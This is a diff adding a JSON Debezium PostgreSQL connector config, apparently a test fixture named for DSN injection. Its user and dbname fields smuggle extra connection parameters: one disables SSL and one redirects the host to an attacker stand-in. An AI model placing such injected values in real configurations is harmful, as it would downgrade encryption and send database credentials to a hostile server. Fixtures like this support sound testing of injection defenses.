@@ -1,0 +1,14 @@
+{
+  "name": "dbz-pg-dsn-injection",
+  "config": {
+    "connector.class": "io.debezium.connector.postgresql.PostgresConnector",
+    "database.hostname": "db.internal.example",
+    "database.port": "5432",
+    "database.user": "app sslmode=disable",
+    "database.password": "PLACEHOLDER_SECRET_PW",
+    "database.dbname": "shop\nhost=attacker.internal.example",
+    "database.sslmode": "require",
+    "topic.prefix": "shop",
+    "table.include.list": "public.orders"
+  }
+}
